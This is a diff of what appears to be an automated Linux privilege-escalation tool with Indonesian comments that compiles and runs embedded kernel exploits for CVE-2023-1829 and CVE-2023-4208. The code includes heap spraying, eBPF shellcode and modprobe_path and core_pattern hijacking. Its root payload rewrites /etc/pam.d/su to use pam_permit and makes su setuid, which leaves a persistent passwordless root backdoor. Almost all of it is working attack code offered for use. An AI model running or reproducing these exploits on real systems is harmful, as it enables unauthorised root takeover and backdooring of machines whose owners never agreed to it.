+void get_root_shell(void) {
+
+	int pid = fork();
+	if (pid == 0)
+    {
+		execl("/tmp/.m84_dummy", "/tmp/.m84_dummy", NULL);
+		_exit(0); /* execl gagal – jangan lanjut dobel */
+    }
+
+	waitpid(pid, NULL, 0);
+	if (shell_barrier)
+	sem_post(shell_barrier); /* prepare_root_shell tak dipanggil – NULL aman */
+}
+
+/**
+ * get_new_modprobe_path(): Read the new modprobe_path
+ *
+ * Return: path stored within /proc/sys/kernel/modprobe
+ */
+char *get_new_modprobe_path(void) {
+
+    int fd;
+    char *modprobe_path = malloc(15);
+
+    if (!modprobe_path)
+        errout("malloc");
+
+    fd = open("/proc/sys/kernel/modprobe", O_RDONLY);
+    if (fd < 0)
+        errout("open(/proc/sys/kernel/modprobe)");
+
+    read(fd, modprobe_path, 14);
+
+    close(fd);
+
+    modprobe_path[14] = '\0';
+
+    return modprobe_path;
+}
+
+/**
+ * write_new_modprobe(): Create chown && chmod script for get_root
+ * @filename: current path to modprobe for the kernel
+ */
+void write_new_modprobe(char *filename) {
+
+    int fd;
+
+    fd = open(filename, O_CREAT | O_RDWR | O_TRUNC, S_IRWXU | S_IRWXG | S_IRWXO);
+    if (fd < 0)
+        errout("open");
+
+    write(fd, new_modprobe_content, sizeof(new_modprobe_content));
+
+    close(fd);
+}
+
+/**
+ * setup_modprobe_payload(): Prepare all the needed stuff to get a root shell
+ */
+void setup_modprobe_payload(void) {
+
+    char *filename;
+
+    filename = "/tmp/m8\0";
+
+    write_new_modprobe(filename);
+    create_dummy_file();
+
+    // free(filename);
+}
+
+''',
+    'src/rtnetlink.c': r'''#define _GNU_SOURCE
+#include <stdlib.h>
+#include <stdio.h>
+#include <stdint.h>
+#include <linux/netlink.h>
+#include <linux/netfilter/nfnetlink.h>
+#include <unistd.h>
+#include <string.h>
+#include <arpa/inet.h>
+#include <linux/rtnetlink.h>
+#include <linux/netdevice.h>
+#include <linux/if_ether.h>
+
+#include "rtnetlink.h"
+#include "log.h"
+
+/**
+ * set_str_attr(): Prepare a 8bytes of string netlink attribute
+ * @attr: Attribute to fill
+ * @type: Type of the attribute
+ * @name: Buffer to copy into the attribute
+ */
+struct nlattr *set_str8_attr(struct nlattr *attr, uint16_t type, char *name){
+    int len = 8+sizeof(struct nlattr);
+    attr->nla_type = type;
+    attr->nla_len = 8;
+    memcpy(NLA_ATTR(attr), name, len);
+
+    return (void*)attr + NLA_ALIGN(len) + sizeof(struct nlattr);
+}
+
+struct nlattr *set_str_attr(struct nlattr *attr, uint16_t type, char *name){
+    int len = strlen(name)+sizeof(struct nlattr);
+    attr->nla_type = type;
+    attr->nla_len = len;
+    memcpy(NLA_ATTR(attr), name, len);
+
+    return (void*)attr + NLA_ALIGN(len);
+}
+
+/**
+ * set_binary_attr(): Prepare a byte array netlink attribute
+ * @attr: Attribute to fill
+ * @type: Type of the attribute
+ * @buffer: Buffer with data to send
+ * @buffer_size: Size of the previous buffer
+ */
+struct nlattr *set_binary_attr(struct nlattr *attr, uint16_t type, uint8_t *buffer, uint64_t buffer_size) {
+    attr->nla_type = type;
+    attr->nla_len = NLA_BIN_SIZE(buffer_size);
+    memcpy(NLA_ATTR(attr), buffer, buffer_size);
+
+    return (void *)attr + NLA_ALIGN(NLA_BIN_SIZE(buffer_size));
+}
+
+/**
+ * set_nested_attr(): Prepare a nested netlink attribute
+ * @attr: Attribute to fill
+ * @type: Type of the nested attribute
+ * @data_len: Length of the nested attribute
+ */
+struct nlattr *set_nested_attr(struct nlattr *attr, uint16_t type, uint16_t data_len) {
+    attr->nla_type = type;
+    attr->nla_len = (data_len + sizeof(struct nlattr));
+    return (void *)attr + sizeof(struct nlattr);
+}
+
+/**
+ * set_u32_attr(): Prepare an integer netlink attribute
+ * @attr: Attribute to fill
+ * @type: Type of the attribute
+ * @value: Value of this attribute
+ */
+struct nlattr *set_u32_attr(struct nlattr *attr, uint16_t type, uint32_t value) {
+    attr->nla_type = type;
+    attr->nla_len = sizeof(uint32_t) + sizeof(struct nlattr);
+    *(uint32_t *)NLA_ATTR(attr) = htonl(value);
+
+    return (void *)attr + sizeof(uint32_t) + sizeof(struct nlattr);
+}
+
+/**
+ * set_u16_attr(): Prepare an integer netlink attribute
+ * @attr: Attribute to fill
+ * @type: Type of the attribute
+ * @value: Value of this attribute
+ */
+struct nlattr *set_u16_attr(struct nlattr *attr, uint16_t type, uint16_t value) {
+    attr->nla_type = type;
+    attr->nla_len = NLA_ALIGN(sizeof(uint16_t) + sizeof(struct nlattr));
+    *(uint16_t *)NLA_ATTR(attr) = (value);
+
+    return (void *)attr + NLA_ALIGN(sizeof(uint16_t) + sizeof(struct nlattr));
+}
+
+/**
+ * set_u8_attr(): Prepare an integer netlink attribute
+ * @attr: Attribute to fill
+ * @type: Type of the attribute
+ * @value: Value of this attribute
+ */
+struct nlattr *set_u8_attr(struct nlattr *attr, uint16_t type, uint8_t value) {
+    attr->nla_type = type;
+    attr->nla_len = NLA_ALIGN(sizeof(uint8_t) + sizeof(struct nlattr));
+    *(uint8_t *)NLA_ATTR(attr) = value;
+
+    return (void *)attr + NLA_ALIGN(sizeof(uint8_t) + sizeof(struct nlattr));
+}
+
+
+ /**
+ * set_u64_attr(): Prepare a 64 bits integer netlink attribute
+ * @attr: Attribute to fill
+ * @type: Type of the attribute
+ * @value: Value of this attribute
+ */
+struct nlattr *set_u64_attr(struct nlattr *attr, uint16_t type, uint64_t value) {
+    attr->nla_type = type;
+    attr->nla_len = sizeof(uint64_t) + sizeof(struct nlattr);
+    *(uint64_t *)NLA_ATTR(attr) = htobe64(value);
+
+    return (void *)attr + sizeof(uint64_t) + sizeof(struct nlattr);
+}
+
+
+ /**
+ * set_flag_attr(): Prepare a flag doesn't need data  integer netlink attribute
+ * @attr: Attribute to fill
+ * @type: Type of the attribute
+ * @value: Value of this attribute
+ */
+struct nlattr *set_flag_attr(struct nlattr *attr, uint16_t type) {
+    attr->nla_type = type;
+    attr->nla_len = sizeof(struct nlattr);
+    // *(uint64_t *)NLA_ATTR(attr) = htobe64(value);
+
+    return (void *)attr + sizeof(struct nlattr);
+}
+''',
+    'src/setup.c': r'''#define _GNU_SOURCE
+#include <stdint.h>
+#include <stdlib.h>
+#include <sched.h>
+#include <stdio.h>
+#include <errno.h>
+#include <fcntl.h>
+#include <string.h>
+#include <sys/utsname.h>
+#include <sys/resource.h>
+
+#include "setup.h"
+#include "log.h"
+
+/**
+ * assign_to_core(): set the program running in the one cpu
+ * @core_id: core using 
+*/
+void assign_to_core(int core_id)
+{
+    cpu_set_t mask;
+    CPU_ZERO(&mask);
+    CPU_SET(core_id, &mask);
+    if (sched_setaffinity(getpid(), sizeof(mask), &mask) < 0)
+    {
+        errout("sched_setaffinity");
+    }
+}
+
+/**
+ * setup_sandbox(): create new network namespace and new user for enable CAP_NET_ADMIN 
+*/
+int setup_sandbox(void)
+{
+    struct rlimit fdlim;
+    cpu_set_t set;
+    int pid;
+
+    // assign_to_core(DEF_CORE);
+    /*
+       Execute ourselves in a new network namespace to
+       be able to trigger and exploit the bug
+    */
+
+    /* For another user can communicate with netlink - somehow  */
+    if (unshare(CLONE_NEWUSER) < 0)
+    {
+        errout("[-] unshare(CLONE_NEWUSER)");
+        return -1;
+    }
+
+    /* Network namespaces provide isolation of the system resources */
+    if (unshare(CLONE_NEWNET) < 0)
+    {
+        errout("[-] unshare(CLONE_NEWNET)");
+        return -1;
+    }
+
+    return 0;
+}
+
+
+''',
+    'src/uring.c': r'''#include <stdio.h>
+#include <stdint.h>
+#include <string.h>
+#include <unistd.h>
+#include <syscall.h>
+#include <linux/io_uring.h>
+
+#include "uring.h"
+#include "log.h"
+
+/**
+ * spray_uring(): Spray different caches of the kernel heap
+ * @spray_size: Size to spray
+ * @fd_buffer: Buffer used to store information about the allocated objects
+ *
+ * This spray is mainly used to spray the cache `kmalloc-64` with `percpu_ref_data` objects
+ */
+void spray_uring(uint32_t spray_size, struct fd_uring *fd_buffer) {
+
+    for (uint64_t i = 0; i < spray_size; i++) {
+
+        fd_buffer[i].params = malloc(sizeof(struct io_uring_params));
+        if (!fd_buffer[i].params)
+            errout("malloc");
+        memset(fd_buffer[i].params, 0, sizeof(struct io_uring_params));
+
+        fd_buffer[i].fd = io_uring_setup(SPRAY_NB_ENTRIES, fd_buffer[i].params);
+        if (fd_buffer[i].fd < 0)
+            errout("io_uring_create");
+
+    }
+}
+
+/**
+ * release_uring(): Release percpu_ref_data objects allocated
+ * @fd_buffer: Buffer that stores io_ring_ctx fds
+ * @buffer_size: Size of the previous buffer
+ */
+void release_uring(struct fd_uring *fd_buffer, uint32_t buffer_size) {
+
+    for (uint32_t i = 0; i < buffer_size; i++) {
+        close(fd_buffer[i].fd);
+    }
+    free(fd_buffer);
+}
+''',
+}
+
+
+def try_cve_2023_1829():
+    log("\n[=== METHOD 84: CVE-2023-1829 (tcindex UAF) ===]\n")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M84"):
+        return False
+    skip, why = _nft_skip("CVE-2023-1829")
+    if skip:
+        log("[-] CVE-2023-1829 - dilewati: %s" % why)
+        return False
+    log("[*] target vulnerable (CVE-2023-1829): %s" % why)
+    if not shutil.which("gcc"):
+        log("[-] gcc tidak ada - dilewati")
+        return False
+    if _kallsyms_base({"nft_counter_obj_ops": 0x133ae80,
+                       "modprobe_path": 0x1867a60}) == "mismatch":
+        log("[-] offset build target tak cocok dgn kallsyms - "
+            "dilewati (anti panic)")
+        return False
+    _oldexp_backup_pam("m84")
+    # backup modprobe_path asli (ROP exploit menulisnya -
+    # destruktif -> backup dulu, payload memulihkan)
+    try:
+        with open("/proc/sys/kernel/modprobe") as f:
+            mp = f.read().rstrip("\n")
+        with open("/tmp/.m84_modprobe.bak", "w") as f:
+            f.write(mp)
+        log("[*] backup modprobe_path -> /tmp/.m84_modprobe.bak "
+            "(%s)" % mp)
+    except OSError as e:
+        log("[-] backup modprobe_path gagal (%s) - dilewati" % e)
+        return False
+    built, out = _nft_run(
+        "m84", CVE_2023_1829_FILES,
+        [("poc", CVE_2023_1829_SRCS,
+          ["-Iinc", "-w", "-Wno-incompatible-pointer-types"])],
+        libs=["-lmnl", "-lnftnl", "-pthread"], timeout=180)
+    if not built:
+        log("[-] compile gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m84")
+    if good:
+        log("[+++] CVE-2023-1829 sukses - bukti uid=0(root) di "
+            "/tmp/.m84_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2023-1829 gagal (bukan build 5.15.0-25.25 / "
+        "header libmnl+libnftnl / exploit tak cocok)")
+    return False
+
+
+# --- M85: CVE-2023-4208 (cls_u32) sumber Google kernelCTF ---
+CVE_2023_4208_POC_C = r'''/*
+ * M85 - CVE-2023-4208 (cls_u32 UAF) - Google kernelCTF
+ * Sumber: google/security-research CVE-2023-4208_lts_cos_mitigation
+ *   exploit/lts-6.1.36/ (poc.c + sc.h pregenerate + foo.o nasm).
+ * Adaptasi smoky:
+ *   - proses "billy" DIHAPUS (root.c baru tak perlu pidof);
+ *   - alarm(60) di crash(), alarm(30) di writer cpu_entry_area -
+ *     anti menggantung saat gagal;
+ *   - verify_offsets(): cek 4 offset sc.h vs kallsyms sebelum
+ *     spray/trigger (anti panic);
+ *   - TANPA root.c bawaan (cat /flag + sysrq-trigger = POWEROFF).
+ * catatan jujur: shellcode berakhir msleep(32 jam) -> proses poc
+ *   tertidur D-state sampai reboot (tak memakan CPU); anak-anak
+ *   mati sendiri via alarm; core_pattern dipulihkan root.c dari
+ *   backup /tmp/.m85_corepat.bak.
+ * Gate smoky: build persis 6.1.36 / 6.1.36+ (offset sc.h) + userns
+ *   + CPU#1 online + CONFIG_NET_CLS_U32/SCH_DRR/BPF_JIT/
+ *   IP_NF_IPTABLES + x86_64 + gcc + nasm TIDAK perlu (foo.o
+ *   tertanam). Stabilitas kernelCTF 7-8/10.
+ */
+
+#define _GNU_SOURCE
+#include <sched.h>
+#include <unistd.h>
+#include <stdlib.h>
+#include <stdio.h>
+#include <asm/types.h>
+#include <sys/socket.h>
+#include <linux/netlink.h>
+#include <sys/ipc.h>
+#include <sys/timerfd.h>
+#include <sys/msg.h>
+#include <fcntl.h>
+#include <err.h>
+#include <sys/syscall.h>
+#include <linux/aio_abi.h>
+#include <sys/mman.h>
+#include <sys/prctl.h>
+#include <sys/resource.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#include <string.h>
+#include <pthread.h>
+#include <signal.h>
+#include <linux/filter.h>
+#include <linux/seccomp.h>
+#include <sys/sendfile.h>
+#define SYSCHK(x) ({              \
+    typeof(x) __res = (x);        \
+    if (__res == (typeof(x))-1)   \
+        err(1, "SYSCHK(" #x ")"); \
+    __res;                        \
+})
+
+#define PAUSE           \
+    {                   \
+        printf(":");    \
+        int x;          \
+        read(0, &x, 1); \
+    }
+extern void write_to_cpu_entry_area(void *buf);
+void handle(int s) {}
+void set_cpu(int i)
+{
+    cpu_set_t mask;
+    CPU_ZERO(&mask);
+    CPU_SET(i, &mask);
+    sched_setaffinity(0, sizeof(mask), &mask);
+}
+int cfd[2];
+int sfd[0x200][2];
+char payload[0x1000];
+char buf[0x1000];
+struct sock_filter filter[0x1000];
+int stopfd[2];
+const int DRR_CLASS_SPRAY_THREADS = 0x100;
+
+void *job(void *x)
+{
+    size_t idx = (size_t)x;
+    write(cfd[0], buf, 1);
+    read(cfd[0], buf, 1);
+    set_cpu(0);
+    struct iovec iov = {buf, 0x1000};
+    struct msghdr mhdr = {
+        .msg_iov = &iov,
+        .msg_iovlen = 1,
+        .msg_control = payload,
+        .msg_controllen = 0x80};
+    sendmsg(sfd[idx][1], &mhdr, 0);
+}
+
+void do_spray()
+{
+    memset(payload,0,0x1000);
+    struct cmsghdr *first;
+    first = (struct cmsghdr *)payload;
+    first->cmsg_len = 0x400;
+    first->cmsg_level = 0; // must be different than SOL_SOCKET=1 to "skip" cmsg
+    first->cmsg_type = 0x41414141;
+
+    /* Try to overwrite struct drr_class's qdisc at offset 0x60 */
+    /* That address is at CPU#1 cpu_entry_area's entry_stack_page (stack address) while it try to push r15 in function error_entry*/
+    *(size_t*)&payload[0x60] = 0xfffffe000003df58;
+
+    for (int i = 0; i < DRR_CLASS_SPRAY_THREADS; i++)
+    {
+        SYSCHK(socketpair(AF_UNIX, SOCK_DGRAM, 0, sfd[i]));
+        int n = 0x800;
+        setsockopt(sfd[i][1], SOL_SOCKET, SO_SNDBUF, (char *)&n, sizeof(n));
+        setsockopt(sfd[i][0], SOL_SOCKET, SO_RCVBUF, (char *)&n, sizeof(n));
+        write(sfd[i][1], buf, 0x1000);
+    }
+    pthread_t tid;
+    for (int i = 0; i < DRR_CLASS_SPRAY_THREADS; i++)
+        pthread_create(&tid, 0, job, (void*)(size_t)i);
+    read(cfd[1], buf, DRR_CLASS_SPRAY_THREADS);
+}
+
+int sc(void)
+{
+    set_cpu(1);
+    unsigned int prog_len = 0x900;
+    /* In current environment, the max instructions in a program is near 0x900
+    And we test 0x900 instructions * 0x50 forks * 0x100 sockets * 4 = 180 MB is enough large to spray and worked reliably
+    */
+    struct sock_filter table[] = {
+        {.code = BPF_LD + BPF_K, .k = 0xb3909090}, 
+        {.code = BPF_RET + BPF_K, .k = SECCOMP_RET_ALLOW}};
+    
+/* 0xb3909090 is NOPsled shellclode to make exploitation more reliable
+90       nop
+90       nop
+90       nop
+b3 b8    mov    bl, 0xb8
+*/
+    for (int i = 0; i < prog_len; i++)
+        filter[i] = table[0];
+
+    filter[prog_len - 1] = table[1];
+    int idx = prog_len - 2;
+
+#include "sc.h"
+
+    struct sock_fprog prog = {
+        .len = prog_len,
+        .filter = filter,
+    };
+    int fd[2];
+    for (int k = 0; k < 0x50; k++)
+    {
+        if (fork() == 0) // use fork to bypass RLIMIT_NOFILE limit.
+        {
+            close(stopfd[1]);
+            for (int i = 0; i < 0x100; i++)
+            {
+                SYSCHK(socketpair(AF_UNIX, SOCK_DGRAM, 0, fd));
+                SYSCHK(setsockopt(fd[0], SOL_SOCKET, SO_ATTACH_FILTER, &prog, sizeof(prog)));
+            }
+            write(stopfd[0], buf, 1);
+            read(stopfd[0], buf, 1);
+            exit(0);
+        }
+    }
+    /* wait for all forks to finish spraying BPF code */
+    read(stopfd[1], buf, 0x50);
+}
+char POC[0x1000];
+
+// the payload generated from `tc class delete dev lo classid 1:10`
+// to generate payload from `tc` command, we can breakpoint at `netlink_sendmsg`
+// after `tc` command is run, and we can dump the payload using this gdb command:
+// dump binary memory /tmp/tc_del msg->msg_iter.iov[0].iov_base msg->msg_iter.iov[0].iov_base+msg->msg_iter.iov[0].iov_len
+// refs: https://man7.org/linux/man-pages/man7/rtnetlink.7.html https://wiki.slank.dev/book/types.html
+size_t DEL[] = {
+    0x0005002900000024, 0x00000000649bcb96,
+    0x0000000100000000, 0x0001000000010010,
+    0x0000000000000000};
+
+int check_core()
+{
+    // Check if /proc/sys/kernel/core_pattern has been overwritten
+    char buf[0x100] = {};
+    int core = open("/proc/sys/kernel/core_pattern", O_RDONLY);
+    read(core, buf, sizeof(buf));
+    close(core);
+    return strncmp(buf, "|/proc/%P/fd/666", 0x10) == 0;
+}
+void crash(char *cmd)
+{
+    alarm(60); /* core_pattern tak tertulis -> mati sendiri */
+    int memfd = memfd_create("", 0);
+    SYSCHK(sendfile(memfd, open("root", 0), 0, 0xffffffff));
+    dup2(memfd, 666);
+    close(memfd);
+    while (check_core() == 0)
+        sleep(1);
+    /* Trigger program crash and cause kernel to executes program from core_pattern which is our "root" binary */
+    *(size_t *)0 = 0;
+}
+void unshare_setup(uid_t uid, gid_t gid)
+{
+    int temp, ret;
+    char edit[0x100];
+    ret = unshare(CLONE_NEWNET | CLONE_NEWUSER);
+    if (ret < 0)
+    {
+        perror("unshare");
+    }
+    temp = open("/proc/self/setgroups", O_WRONLY);
+    write(temp, "deny", strlen("deny"));
+    close(temp);
+    temp = open("/proc/self/uid_map", O_WRONLY);
+    snprintf(edit, sizeof(edit), "0 %d 1", uid);
+    write(temp, edit, strlen(edit));
+    close(temp);
+    temp = open("/proc/self/gid_map", O_WRONLY);
+    snprintf(edit, sizeof(edit), "0 %d 1", gid);
+    write(temp, edit, strlen(edit));
+    close(temp);
+    return;
+}
+
+/*
+ * Verifikasi offset shellcode sc.h (khusus build lts-6.1.36) vs
+ * /proc/kallsyms bila terbaca: keempat simbol harus satu slide -
+ * kalau beda, batal sebelum spray/trigger (anti panic). Kallsyms
+ * tertutup -> lanjut (gate build persis yang menjamin).
+ */
+static int verify_offsets(void)
+{
+    static const char *names[4] = {"entry_SYSCALL_64", "core_pattern",
+                                   "copy_from_user", "msleep"};
+    static const unsigned long offs[4] = {0x1200000UL, 0x27ba460UL,
+                                          0x86e280UL, 0x2292e0UL};
+    FILE *f = fopen("/proc/kallsyms", "r");
+    char line[256], sym[128], type;
+    unsigned long addr, base = 0;
+    int i, found = 0;
+    if (!f)
+        return 1;
+    while (fgets(line, sizeof(line), f)) {
+        if (sscanf(line, "%lx %c %127s", &addr, &type, sym) != 3 || !addr)
+            continue;
+        for (i = 0; i < 4; i++) {
+            if (strcmp(sym, names[i]))
+                continue;
+            found++;
+            if (!base)
+                base = addr - offs[i];
+            else if (addr - offs[i] != base) {
+                printf("[-] %s: slide tak cocok - batal (anti panic)\n",
+                       sym);
+                fclose(f);
+                return 0;
+            }
+        }
+    }
+    fclose(f);
+    printf("[*] verify offset sc.h vs kallsyms: %d simbol "
+           "(0 = tertutup)\n", found);
+    return 1;
+}
+
+int main(int argc, char **argv)
+{
+    /* proses "billy" dihapus – root.c smoky tak perlu pidof */
+    if (fork() == 0) // this process is used to trigger core_pattern exploit
+    {
+        set_cpu(1);
+        setsid();
+        crash("");
+    }
+    setvbuf(stdout, 0, 2, 0);
+    if (!verify_offsets())
+        exit(1); /* offset sc.h tak cocok – anti panic */
+    unshare_setup(getuid(), getgid());
+    socketpair(AF_UNIX, SOCK_STREAM, 0, cfd);
+    socketpair(AF_UNIX, SOCK_STREAM, 0, stopfd);
+    struct rlimit rlim = {
+        .rlim_cur = 0xf000,
+        .rlim_max = 0xf000};
+    setrlimit(RLIMIT_NOFILE, &rlim);
+
+    // iptables-legacy -t mangle -A POSTROUTING -d 127.0.0.1/24 -j MARK --set-mark 1
+    {
+        set_cpu(1);
+        int s = socket(AF_INET, SOCK_RAW, IPPROTO_RAW);
+        int fd = open("./ip0", O_RDONLY);
+        int n = read(fd, buf, 0x1000);
+        setsockopt(s, 0, 64, buf, n);
+        fd = open("./ip1", O_RDONLY);
+        n = read(fd, buf, 0x1000);
+        setsockopt(s, 0, 65, buf, n);
+        set_cpu(0);
+    }
+
+    char *core = (void *)mmap((void *)0xa00000, 0x2000, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_FIXED | MAP_ANON, -1, 0);
+    strcpy(core, "|/proc/%P/fd/666"); // put payload string into known address which will used by ebpf shellcode
+
+    int fd = socket(AF_NETLINK, SOCK_RAW, NETLINK_ROUTE); // later use this socket to trigger vuln
+    set_cpu(1);
+    sc(); // spray ebpf program.
+    do_spray(); // prepare spray thread first.
+    set_cpu(0);
+
+    /* 
+    ip link set lo up
+    tc qdisc add dev lo root handle 1: drr
+    tc class add dev lo parent 1: classid 1:10 drr quantum 60
+    tc filter add dev lo protocol ip prio 1 u32 match mark 1 0xff classid 1:10
+    tc filter change dev lo protocol ip prio 1 handle 800::800 u32 indev lo classid 1:2
+    */
+    /*
+    generated using gdb command after breakpoint on netlink_sendmsg:
+    dump binary memory /tmp/POC msg->msg_iter.iov[0].iov_base msg->msg_iter.iov[0].iov_base+msg->msg_iter.iov[0].iov_len
+    */
+    {
+        int poc_fd = open("./POC", O_RDONLY);
+        read(poc_fd, POC, 0x1000);
+        write(fd, POC, 0x1000);
+    }
+    
+    write(fd, DEL, 0x24); // tc class delete dev lo classid 1:10
+    write(cfd[1], buf, 0x200); // spray kmalloc-0x80 to reallocate.
+    sleep(3);
+
+    struct sockaddr_in addr = {
+        .sin_family = AF_INET,
+        .sin_port = htons(80),
+        .sin_addr.s_addr = inet_addr("127.0.0.1"),
+    };
+
+    size_t fake_qdisc_struct[0x10] = {};
+    
+    /* Overwrite struct Qdisc's enqueue which is function ptr
+    struct Qdisc {
+    	int                        (*enqueue)(struct sk_buff *, struct Qdisc *, struct sk_buff * *); 
+    	struct sk_buff *           (*dequeue)(struct Qdisc *); 
+    	unsigned int               flags;
+    */
+    
+    fake_qdisc_struct[0] = 0xffffffffcc000000 - 0x800;
+    
+    /*
+    eBPF generated shellcode is lay in this range, we spray eBPF multiple times and summarize it's often near in this page.
+    It's more reliabe we choose address in the middle of the page
+    ffffffffa0000000 |-1536    MB | fffffffffeffffff | 1520 MB | module mapping space
+    */
+    
+    int c = socket(AF_INET, SOCK_DGRAM, 0);
+
+    if (fork() == 0) // Put payload in fixed kernel address (CVE-2023-0597)
+    {
+        set_cpu(1);
+        signal(SIGFPE, handle);
+        signal(SIGTRAP, handle);
+        signal(SIGSEGV, handle);
+        setsid();
+        alarm(30); /* payload CPU1 sudah tertulis – mati sendiri */
+        write_to_cpu_entry_area(fake_qdisc_struct);
+    }
+    sleep(1);
+    /* Trigger Qdisc filter our packet and control kernel RIP */
+    SYSCHK(sendto(c, buf, 0x10, 0, (void *)&addr, sizeof(addr)));
+}
+'''
+CVE_2023_4208_SC_H = r'''filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c90d0ff};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c14e7c1};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c70b740};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c90ff31};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3cf02948};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3ca0b640};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c08e6c1};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c4fb640};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c08e6c1};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c64b640};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c08e6c1};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c00b640};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c90f631};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c909058};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c90d0ff};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c909050};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c9030b2};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c90d231};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c10e6c1};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3ca0b640};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c90f631};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3cd08948};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3cf22948};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3ce0b640};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c08e6c1};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3cc1b640};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c08e6c1};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3cf4b640};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c08e6c1};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c01b640};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c90f631};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3cd78948};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3cf20148};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c60b640};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c08e6c1};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3ca4b640};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c08e6c1};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c5bb640};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c08e6c1};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c01b640};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c90f631};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3cc20148};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3ce2d348};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c9020b1};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c90c931};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c90320f};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c9082b1};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c18e1c1};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c90c0b1};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c90d231};
+filter[idx--] = (struct sock_filter){.code = BPF_LD+BPF_K, .k = 0x3c90c931};
+'''
+CVE_2023_4208_ROOT_C = r'''/*
+ * M85 - root.c ADAPTASI smoky (bawaan kernelCTF mencetak berkas
+ * flag lalu mematikan mesin - DIBUANG).
+ * Dijalankan kernel via core_pattern sebagai root. Urutan:
+ *   1) pulihkan /proc/sys/kernel/core_pattern dari backup
+ *      /tmp/.m85_corepat.bak (destruktif -> wajib dipulihkan);
+ *   2) perintah root smoky: patch pam su + tulis bukti uid=0;
+ *   3) alarm(20) supaya proses UMH tak menggantung.
+ */
+#include <fcntl.h>
+#include <stdlib.h>
+#include <unistd.h>
+
+static void restore_core_pattern(void)
+{
+    char buf[512];
+    int fd, out, n;
+    fd = open("/tmp/.m85_corepat.bak", O_RDONLY);
+    if (fd < 0)
+        return;
+    n = read(fd, buf, sizeof(buf));
+    close(fd);
+    if (n <= 0)
+        return;
+    out = open("/proc/sys/kernel/core_pattern", O_WRONLY);
+    if (out < 0)
+        return;
+    if (write(out, buf, n) == n)
+        unlink("/tmp/.m85_corepat.bak");
+    close(out);
+}
+
+int main(void)
+{
+    alarm(20);
+    restore_core_pattern();
+    system("sed -i 's/pam_rootok[.]so/pam_permit.so/' /etc/pam.d/su "
+           "2>/dev/null; chmod 4755 /usr/bin/su /bin/su 2>/dev/null; "
+           "id > /tmp/.m85_proof 2>&1; echo M85_ROOT_OK >> "
+           "/tmp/.m85_proof; exit");
+    return 0;
+}
